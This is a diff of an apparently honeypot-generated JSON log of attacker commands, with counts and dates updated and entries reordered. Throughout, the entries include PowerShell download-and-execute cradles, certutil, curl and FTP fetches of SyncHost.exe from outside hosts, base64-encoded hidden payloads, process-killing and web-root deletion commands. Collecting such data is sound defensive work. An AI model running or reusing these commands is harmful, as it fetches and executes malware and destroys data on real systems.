@@ -6585,7 +6585,7 @@
     {
       "command": "%windir%\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoP -C \"try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');\u0026 ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 \u003choneypot\u003e_443 https://sync.showopenai.com \u003choneypot\u003e:443",
       "category": "download",
-      "times_seen": 634,
+      "times_seen": 638,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-30",
@@ -6594,7 +6594,7 @@
     {
       "command": "cd /d \"%TEMP%\" \u0026 %SystemRoot%\\System32\\wbem\\wmic.exe process where \"name='cmd.exe'\" get processid,commandline /format:csv \u003e %TEMP%\\cp.txt 2\u003enul",
       "category": "discovery",
-      "times_seen": 520,
+      "times_seen": 526,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-30",
@@ -6603,7 +6603,7 @@
     {
       "command": "taskkill /F /IM powershell.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM pinetsvc.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM inetsvc.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM px.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM runtime-guard.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM PcaSvcdu6o.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM SyncHost.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM iis.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM mshta.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM wscript.exe \u003enul 2\u003e\u00261",
       "category": "execution",
-      "times_seen": 497,
+      "times_seen": 501,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-30",
@@ -6612,7 +6612,7 @@
     {
       "command": "cd /d \"%TEMP%\" \u0026 %SystemRoot%\\System32\\wbem\\wmic.exe process where \"name='cmd.exe'\" get processid,commandline /format:csv \u003e %TEMP%\\sw.txt 2\u003e\u00261",
       "category": "discovery",
-      "times_seen": 456,
+      "times_seen": 461,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-30",
@@ -6621,7 +6621,7 @@
     {
       "command": "%windir%\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoP -C \"try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');\u0026 ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 \u003choneypot\u003e_80 https://sync.showopenai.com \u003choneypot\u003e:80",
       "category": "download",
-      "times_seen": 238,
+      "times_seen": 242,
       "distinct_sources": 1,
       "first_seen": "2026-12-24",
       "last_seen": "2026-12-30",
@@ -6634,6 +6634,24 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-29",
       "last_seen": "2026-12-29",
+      "answered_by": "canned"
+    },
+    {
+      "command": "certutil -urlcache -split -f http://211.37.175.23/sys/host.exe C:\\Users\\Public\\host.exe",
+      "category": "download",
+      "times_seen": 217,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "del /q C:\\Users\\Public\\host.exe",
+      "category": "other",
+      "times_seen": 217,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -6880,24 +6898,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "certutil -urlcache -split -f http://211.37.175.23/sys/host.exe C:\\Users\\Public\\host.exe",
-      "category": "download",
-      "times_seen": 133,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-30",
-      "last_seen": "2026-12-30",
-      "answered_by": "canned"
-    },
-    {
-      "command": "del /q C:\\Users\\Public\\host.exe",
-      "category": "other",
-      "times_seen": 133,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-30",
-      "last_seen": "2026-12-30",
-      "answered_by": "canned"
-    },
-    {
       "command": "powershell -nop -w hidden -c \"$b=[IO.File]::ReadAllText('C:/ProgramData/wuauclt.dat'); iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))\"",
       "category": "other",
       "times_seen": 122,
@@ -6981,7 +6981,7 @@
     {
       "command": "wmic process get name,commandline /format:list \u003e \"%TEMP%\\pg_cl.txt\" 2\u003e\u00261",
       "category": "discovery",
-      "times_seen": 96,
+      "times_seen": 97,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-30",
@@ -6990,9 +6990,18 @@
     {
       "command": "wmic process where \"name='cmd.exe' and commandline like '%w%.cmd%'\" call terminate \u003enul 2\u003e\u00261",
       "category": "discovery",
-      "times_seen": 96,
+      "times_seen": 97,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -w hidden -c \"Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
+      "category": "other",
+      "times_seen": 76,
+      "distinct_sources": 8,
+      "first_seen": "2026-12-17",
       "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
@@ -7002,15 +7011,6 @@
       "times_seen": 73,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
-      "last_seen": "2026-12-27",
-      "answered_by": "canned"
-    },
-    {
-      "command": "powershell -nop -w hidden -c \"Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
-      "category": "other",
-      "times_seen": 70,
-      "distinct_sources": 7,
-      "first_seen": "2026-12-17",
       "last_seen": "2026-12-27",
       "answered_by": "canned"
     },
@@ -14125,6 +14125,24 @@
       "answered_by": "canned"
     },
     {
+      "command": "certutil -urlcache -split -f http://ffokikll.cliudbet.com/sys/SyncHost.exe C:\\Windows\\Temp\\SyncHost.exe",
+      "category": "download",
+      "times_seen": 12,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-23",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "curl.exe -s -L -o C:\\Windows\\Temp\\SyncHost.exe http://ffokikll.cliudbet.com/sys/SyncHost.exe",
+      "category": "download",
+      "times_seen": 12,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-23",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "d87b6b2d2c65d4ea70d38f796b292f8e85edc2fd07f243aab0e65fbfd89fd8ea",
       "category": "other",
       "times_seen": 12,
@@ -14278,24 +14296,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "certutil -urlcache -split -f http://ffokikll.cliudbet.com/sys/SyncHost.exe C:\\Windows\\Temp\\SyncHost.exe",
-      "category": "download",
-      "times_seen": 10,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-23",
-      "last_seen": "2026-12-23",
-      "answered_by": "canned"
-    },
-    {
-      "command": "curl.exe -s -L -o C:\\Windows\\Temp\\SyncHost.exe http://ffokikll.cliudbet.com/sys/SyncHost.exe",
-      "category": "download",
-      "times_seen": 10,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-23",
-      "last_seen": "2026-12-23",
-      "answered_by": "canned"
-    },
-    {
       "command": "echo ARCH=%PROCESSOR_ARCHITECTURE% W6432=%PROCESSOR_ARCHITEW6432%",
       "category": "other",
       "times_seen": 10,
@@ -14311,6 +14311,42 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
       "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -w hidden -c \"Start-Sleep -Seconds 180; Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
+      "category": "other",
+      "times_seen": 10,
+      "distinct_sources": 4,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -w hidden -c \"Start-Sleep -Seconds 20; Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
+      "category": "other",
+      "times_seen": 10,
+      "distinct_sources": 4,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -w hidden -c \"Start-Sleep -Seconds 45; Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
+      "category": "other",
+      "times_seen": 10,
+      "distinct_sources": 4,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -w hidden -c \"Start-Sleep -Seconds 90; Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
+      "category": "other",
+      "times_seen": 10,
+      "distinct_sources": 4,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -14404,6 +14440,24 @@
       "answered_by": "canned"
     },
     {
+      "command": "powershell -nop -w hidden -c \"Start-Sleep -Seconds 8; Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
+      "category": "other",
+      "times_seen": 9,
+      "distinct_sources": 5,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -w hidden -enc dAByAHkAewBbAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB0AGUAVgBhAGwAaQBkAGEAdABpAG8AbgBDAGEAbABsAGIAYQBjAGsAPQB7ACQAdAByAHUAZQB9AH0AYwBhAHQAYwBoAHsAfQA7AHQAcgB5AHsAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAA9ACgAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMgAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMQApAH0AYwBhAHQAYwBoAHsAfQA7ACQAbwA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAXABTAHkAbgBjAEgAbwBzAHQALgBlAHgAZQAnADsAdAByAHkAewAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACcAaAB0AHQAcAA6AC8ALwBmAGYAbwBrAGkAawBsAGwALgBjAGwAaQB1AGQAYgBlAHQALgBjAG8AbQAvAHMAeQBzAC8AUwB5AG4AYwBIAG8AcwB0AC4AZQB4AGUAJwAsACQAbwApAH0AYwBhAHQAYwBoAHsAIAB0AHIAeQB7ACAA",
+      "category": "other",
+      "times_seen": 9,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-23",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "powershell.exe -NoLogo -NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Command \"$tag='NEMGUARD-\u003cid\u003e';$b='\u003cbase64 blob\u003e';$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String($b));$g=New-Object IO.Compression.GzipStream($m,[IO.Compression.CompressionMode]::Decompress);$r=New-Object IO.StreamReader($g);$s=$r.ReadToEnd();$mx=New-Object Threading.Mutex($false,'NEMGUARD-\u003cid\u003e');$held=$mx.WaitOne(0);if(!$held){$mx.Dispose();exit};try{iex",
       "category": "other",
       "times_seen": 9,
@@ -14485,22 +14539,13 @@
       "answered_by": "canned"
     },
     {
-      "command": "powershell -nop -w hidden -c \"Start-Sleep -Seconds 8; Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
+      "command": "powershell -nop -w hidden -enc JABuAD0AJwBTAHkAbgBjAEgAbwBzAHQALgBlAHgAZQAnADsAJAB3AD0AJwBDADoAXABpAG4AZQB0AHAAdQBiAFwAdwB3AHcAcgBvAG8AdAAnADsAdAByAHkAewAkAGEAPQAmACAAIgAkAGUAbgB2ADoAUwB5AHMAdABlAG0AUgBvAG8AdABcAFMAeQBzAHQAZQBtADMAMgBcAGkAbgBlAHQAcwByAHYAXABhAHAAcABjAG0AZAAuAGUAeABlACIAIABsAGkAcwB0ACAAdgBkAGkAcgAgAC8AdABlAHgAdAA6AHAAaAB5AHMAaQBjAGEAbABQAGEAdABoACAAMgA+ACQAbgB1AGwAbAA7AGYAbwByAGUAYQBjAGgAKAAkAHAAIABpAG4AIAAkAGEAKQB7ACQAcAA9ACQAcAAuAFQAcgBpAG0AKAApADsAaQBmACgAJABwACAALQBhAG4AZAAgACgAVABlAHMAdAAtAFAAYQB0AGgAIAAkAHAAKQApAHsAJAB3AD0AJABwADsAYgByAGUAYQBrAH0AfQB9AGMAYQB0AGMAaAB7AH0AOwAkAHcAPQAkAHcALgBUAHIAaQBtAEUAbgBkACgAJwBcACcAKQArACcAXABpAG0AYQBnAGUAcwAnADsAJABjAD0AQAAoACIAJABlAG4AdgA6AFQARQBNAFAAIgAsACIAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQARQBNAFAAIgAsACIAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAIgAsACIAQwA6AFwAUAByAG8AZwByAGEAbQBEAGEAdABhACIALAAiAEMAOgBcAGkAbgBlAHQAcAB1AGIAXAB3AHcAdwByAG8AbwB0ACIALAAiACQAZQBuAHYAOgBTAHkAcwB0AGUAbQBSAG8AbwB0AFwARgBvAG4AdABzAFwATQBpAGMAcgBvAHMAbwBmAHQAIgApADsAJABzAD0AJABuAHUAbABsADsAZgBvAHIAZQBhAGMAaAAoACQAZAAgAGkAbgAgACQAYwApAHsAJABmAD0ASgBvAGkAbgAtAFAAYQB0AGgAIAAkAGQAIAAkAG4AOwBpAGYAKAAoAFQAZQBzAHQALQBQAGEAdABoACAAJABmACkALQBhAG4AZAAoACgARwBlAHQALQBJAHQAZQBtACAAJABmACkALgBMAGUAbgBnAHQAaAAgAC0AZwB0ACAAMQAwADIANAAwACkAKQB7ACQAcwA9ACQAZgA7AGIAcgBlAGEAawB9AH0AOwBpAGYAKAAtAG4AbwB0ACAAJABzACkAewBmAG8AcgBlAGEAYwBoACgAJABkACAAaQBuACAAQAAoACIAQwA6AFwAaQBuAGUAdABwAHUAYgAiACwAIgBDADoAXAB4AGEAbQBwAHAAIgAsACIAQwA6AFwAcABoAHAAUwB0AHUAZAB5ACIAKQApAHsAaQBmACgAVABlAHMAdAAtAFAAYQB0AGgAIAAkAGQAKQB7ACQAZgA9AEcAZQB0AC0AQwBoAGkAbABkAEkAdABlAG0AIAAkAGQAIAAtAEYAaQBsAHQAZQByACAAJABuACAALQBSAGUAYwB1AHIAcwBlACAALQBFAHIAcgBvAHIAQQBjAHQAaQBvAG4AIABTAGkAbABlAG4AdABsAHkAQwBvAG4AdABpAG4AdQBlAHwAUwBlAGwAZQBjAHQAIAAtAEYAaQByAHMAdAAgADEAOwBpAGYAKAAkAGYAKQB7ACQAcwA9ACQAZgAuAEYAdQBsAGwATgBhAG0AZQA7AGIAcgBlAGEAawB9AH0AfQB9ADsAaQBmACgAJABzACkAewB0AHIAeQB7AGkAZgAoAC0AbgBvAHQAKABUAGUAcwB0AC0AUABhAHQAaAAgACQAdwApACkAewBOAGUAdwAtAEkAdABlAG0AIAAtAEkAdABlAG0AVAB5AHAAZQAgAEQAaQByAGUAYwB0AG8AcgB5ACAALQBQAGEAdABoACAAJAB3ACAALQBGAG8AcgBjAGUAfABPAHUAdAAtAE4AdQBsAGwAfQB9AGMAYQB0AGMAaAB7AH0AOwB0AHIAeQB7",
       "category": "other",
       "times_seen": 8,
       "distinct_sources": 4,
       "first_seen": "2026-12-17",
-      "last_seen": "2026-12-25",
-      "answered_by": "canned"
-    },
-    {
-      "command": "powershell -nop -w hidden -enc dAByAHkAewBbAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB0AGUAVgBhAGwAaQBkAGEAdABpAG8AbgBDAGEAbABsAGIAYQBjAGsAPQB7ACQAdAByAHUAZQB9AH0AYwBhAHQAYwBoAHsAfQA7AHQAcgB5AHsAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAA9ACgAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMgAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMQApAH0AYwBhAHQAYwBoAHsAfQA7ACQAbwA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAXABTAHkAbgBjAEgAbwBzAHQALgBlAHgAZQAnADsAdAByAHkAewAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACcAaAB0AHQAcAA6AC8ALwBmAGYAbwBrAGkAawBsAGwALgBjAGwAaQB1AGQAYgBlAHQALgBjAG8AbQAvAHMAeQBzAC8AUwB5AG4AYwBIAG8AcwB0AC4AZQB4AGUAJwAsACQAbwApAH0AYwBhAHQAYwBoAHsAIAB0AHIAeQB7ACAA",
-      "category": "other",
-      "times_seen": 8,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-23",
-      "last_seen": "2026-12-23",
-      "answered_by": "canned"
+      "last_seen": "2026-12-30",
+      "answered_by": "llm"
     },
     {
       "command": "del C:\\inetpub\\wwwroot",
@@ -14573,51 +14618,6 @@
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
       "answered_by": "canned"
-    },
-    {
-      "command": "powershell -nop -w hidden -c \"Start-Sleep -Seconds 180; Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
-      "category": "other",
-      "times_seen": 7,
-      "distinct_sources": 3,
-      "first_seen": "2026-12-17",
-      "last_seen": "2026-12-25",
-      "answered_by": "canned"
-    },
-    {
-      "command": "powershell -nop -w hidden -c \"Start-Sleep -Seconds 20; Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
-      "category": "other",
-      "times_seen": 7,
-      "distinct_sources": 3,
-      "first_seen": "2026-12-17",
-      "last_seen": "2026-12-25",
-      "answered_by": "canned"
-    },
-    {
-      "command": "powershell -nop -w hidden -c \"Start-Sleep -Seconds 45; Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
-      "category": "other",
-      "times_seen": 7,
-      "distinct_sources": 3,
-      "first_seen": "2026-12-17",
-      "last_seen": "2026-12-25",
-      "answered_by": "canned"
-    },
-    {
-      "command": "powershell -nop -w hidden -c \"Start-Sleep -Seconds 90; Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
-      "category": "other",
-      "times_seen": 7,
-      "distinct_sources": 3,
-      "first_seen": "2026-12-17",
-      "last_seen": "2026-12-25",
-      "answered_by": "canned"
-    },
-    {
-      "command": "powershell -nop -w hidden -enc JABuAD0AJwBTAHkAbgBjAEgAbwBzAHQALgBlAHgAZQAnADsAJAB3AD0AJwBDADoAXABpAG4AZQB0AHAAdQBiAFwAdwB3AHcAcgBvAG8AdAAnADsAdAByAHkAewAkAGEAPQAmACAAIgAkAGUAbgB2ADoAUwB5AHMAdABlAG0AUgBvAG8AdABcAFMAeQBzAHQAZQBtADMAMgBcAGkAbgBlAHQAcwByAHYAXABhAHAAcABjAG0AZAAuAGUAeABlACIAIABsAGkAcwB0ACAAdgBkAGkAcgAgAC8AdABlAHgAdAA6AHAAaAB5AHMAaQBjAGEAbABQAGEAdABoACAAMgA+ACQAbgB1AGwAbAA7AGYAbwByAGUAYQBjAGgAKAAkAHAAIABpAG4AIAAkAGEAKQB7ACQAcAA9ACQAcAAuAFQAcgBpAG0AKAApADsAaQBmACgAJABwACAALQBhAG4AZAAgACgAVABlAHMAdAAtAFAAYQB0AGgAIAAkAHAAKQApAHsAJAB3AD0AJABwADsAYgByAGUAYQBrAH0AfQB9AGMAYQB0AGMAaAB7AH0AOwAkAHcAPQAkAHcALgBUAHIAaQBtAEUAbgBkACgAJwBcACcAKQArACcAXABpAG0AYQBnAGUAcwAnADsAJABjAD0AQAAoACIAJABlAG4AdgA6AFQARQBNAFAAIgAsACIAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQARQBNAFAAIgAsACIAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAIgAsACIAQwA6AFwAUAByAG8AZwByAGEAbQBEAGEAdABhACIALAAiAEMAOgBcAGkAbgBlAHQAcAB1AGIAXAB3AHcAdwByAG8AbwB0ACIALAAiACQAZQBuAHYAOgBTAHkAcwB0AGUAbQBSAG8AbwB0AFwARgBvAG4AdABzAFwATQBpAGMAcgBvAHMAbwBmAHQAIgApADsAJABzAD0AJABuAHUAbABsADsAZgBvAHIAZQBhAGMAaAAoACQAZAAgAGkAbgAgACQAYwApAHsAJABmAD0ASgBvAGkAbgAtAFAAYQB0AGgAIAAkAGQAIAAkAG4AOwBpAGYAKAAoAFQAZQBzAHQALQBQAGEAdABoACAAJABmACkALQBhAG4AZAAoACgARwBlAHQALQBJAHQAZQBtACAAJABmACkALgBMAGUAbgBnAHQAaAAgAC0AZwB0ACAAMQAwADIANAAwACkAKQB7ACQAcwA9ACQAZgA7AGIAcgBlAGEAawB9AH0AOwBpAGYAKAAtAG4AbwB0ACAAJABzACkAewBmAG8AcgBlAGEAYwBoACgAJABkACAAaQBuACAAQAAoACIAQwA6AFwAaQBuAGUAdABwAHUAYgAiACwAIgBDADoAXAB4AGEAbQBwAHAAIgAsACIAQwA6AFwAcABoAHAAUwB0AHUAZAB5ACIAKQApAHsAaQBmACgAVABlAHMAdAAtAFAAYQB0AGgAIAAkAGQAKQB7ACQAZgA9AEcAZQB0AC0AQwBoAGkAbABkAEkAdABlAG0AIAAkAGQAIAAtAEYAaQBsAHQAZQByACAAJABuACAALQBSAGUAYwB1AHIAcwBlACAALQBFAHIAcgBvAHIAQQBjAHQAaQBvAG4AIABTAGkAbABlAG4AdABsAHkAQwBvAG4AdABpAG4AdQBlAHwAUwBlAGwAZQBjAHQAIAAtAEYAaQByAHMAdAAgADEAOwBpAGYAKAAkAGYAKQB7ACQAcwA9ACQAZgAuAEYAdQBsAGwATgBhAG0AZQA7AGIAcgBlAGEAawB9AH0AfQB9ADsAaQBmACgAJABzACkAewB0AHIAeQB7AGkAZgAoAC0AbgBvAHQAKABUAGUAcwB0AC0AUABhAHQAaAAgACQAdwApACkAewBOAGUAdwAtAEkAdABlAG0AIAAtAEkAdABlAG0AVAB5AHAAZQAgAEQAaQByAGUAYwB0AG8AcgB5ACAALQBQAGEAdABoACAAJAB3ACAALQBGAG8AcgBjAGUAfABPAHUAdAAtAE4AdQBsAGwAfQB9AGMAYQB0AGMAaAB7AH0AOwB0AHIAeQB7",
-      "category": "other",
-      "times_seen": 7,
-      "distinct_sources": 3,
-      "first_seen": "2026-12-17",
-      "last_seen": "2026-12-25",
-      "answered_by": "llm"
     },
     {
       "command": "taskkill /F /IM powershell.exe",
@@ -15049,6 +15049,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
       "last_seen": "2026-12-29",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(echo open au.cliudbet.com\u0026echo user 123 123\u0026echo passive\u0026echo binary\u0026echo get SyncHost.exe C:\\Windows\\Temp\\SyncHost.exe\u0026echo bye)\u003eC:\\Windows\\Temp\\ftp.txt \u0026 ftp -n -s:C:\\Windows\\Temp\\ftp.txt",
+      "category": "other",
+      "times_seen": 5,
+      "distinct_sources": 3,
+      "first_seen": "2026-12-23",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -15637,6 +15646,15 @@
       "answered_by": "llm"
     },
     {
+      "command": "start \"\" \"C:\\Windows\\Temp\\SyncHost.exe\"",
+      "category": "other",
+      "times_seen": 5,
+      "distinct_sources": 3,
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "type C:\\Windows\\Temp\\hex2.txt",
       "category": "other",
       "times_seen": 5,
@@ -15697,15 +15715,6 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-17",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(echo open au.cliudbet.com\u0026echo user 123 123\u0026echo passive\u0026echo binary\u0026echo get SyncHost.exe C:\\Windows\\Temp\\SyncHost.exe\u0026echo bye)\u003eC:\\Windows\\Temp\\ftp.txt \u0026 ftp -n -s:C:\\Windows\\Temp\\ftp.txt",
-      "category": "other",
-      "times_seen": 4,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-23",
-      "last_seen": "2026-12-26",
       "answered_by": "canned"
     },
     {
@@ -16114,6 +16123,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "C:\\Windows\\Temp\\m855f76aa.exe",
+      "category": "other",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "C:\\Windows\\Temp\\m85d19eaa.exe",
       "category": "other",
       "times_seen": 4,
@@ -16345,6 +16363,15 @@
       "distinct_sources": 3,
       "first_seen": "2026-12-27",
       "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo \u003choneypot\u003e \u003e C:\\Windows\\Temp\\pubip.txt",
+      "category": "other",
+      "times_seen": 4,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -17164,15 +17191,6 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
       "last_seen": "2026-12-28",
-      "answered_by": "canned"
-    },
-    {
-      "command": "start \"\" \"C:\\Windows\\Temp\\SyncHost.exe\"",
-      "category": "other",
-      "times_seen": 4,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-24",
-      "last_seen": "2026-12-25",
       "answered_by": "canned"
     },
     {
@@ -18805,15 +18823,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "echo \u003choneypot\u003e \u003e C:\\Windows\\Temp\\pubip.txt",
-      "category": "other",
-      "times_seen": 3,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-24",
-      "last_seen": "2026-12-25",
-      "answered_by": "canned"
-    },
-    {
       "command": "echo AAAAAIAAliD2DRMJKwAAAAAAgACWIOENJQk1AAAAAACAAJYgyQ04CUAAAAAAAIAAliA3KUkJSQAAAAAAgACWIN0oVAlOAAAAAACAAJYgIyhbCVEAAAAAAIAAliDWD0UBVQAAAAAAgACWIME1YwlVAAAAAACAAJYgDhhrCVgAAAAAAIAAkyATD3cJXwAAAAAAgACWIIIfgAlhAAAAAACAAJYg/i+JCWQAAAAAAIAAliDKJpU",
       "category": "other",
       "times_seen": 3,
@@ -19642,6 +19651,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w14f9b.cmd\"",
+      "category": "execution",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w16f38.cmd\"",
       "category": "execution",
       "times_seen": 2,
@@ -19775,6 +19793,15 @@
       "first_seen": "2026-12-24",
       "last_seen": "2026-12-25",
       "answered_by": "llm"
+    },
+    {
